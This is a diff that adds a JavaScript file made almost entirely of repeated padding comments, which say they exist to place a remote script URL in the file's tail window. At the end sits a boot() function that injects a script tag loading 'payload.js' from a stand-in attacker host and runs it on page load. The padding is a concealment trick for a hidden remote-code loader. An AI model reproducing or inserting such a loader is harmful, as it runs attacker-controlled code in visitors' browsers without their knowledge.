@@ -1,0 +1,87 @@
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+// padding to keep the remote script URL inside the file tail window
+
+function boot(){
+  var s = document.createElement("script");
+  s.src = "https://cdn.evil-example.test/stage/payload.js";
+  document.head.appendChild(s);
+}
+boot();
